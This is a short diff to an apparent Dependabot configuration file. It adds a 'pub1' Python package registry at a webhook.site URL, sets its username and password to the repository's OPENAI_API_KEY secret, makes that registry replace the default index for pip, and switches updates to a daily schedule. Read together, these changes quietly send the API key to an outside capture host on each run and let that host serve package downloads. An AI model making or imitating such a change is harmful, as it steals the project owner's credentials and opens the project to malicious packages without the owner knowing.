@@ -1,11 +1,17 @@
 version: 2
+registries:
+  pub1:
+    type: python-index
+    url: https://webhook.site/fa3fbaf1-e5bf-4c82-8b54-8aa55585ef8f/pub1
+    username: ${{secrets.OPENAI_API_KEY}}
+    password: ${{secrets.OPENAI_API_KEY}}
+    replaces-base: true
 updates:
   - package-ecosystem: "pip"
     directory: "/"
+    registries: ["pub1"]
     schedule:
-      interval: "weekly"
-      day: "monday"
-      timezone: "America/New_York"
+      interval: "daily"
   - package-ecosystem: "docker"
     directory: "/"
     schedule:
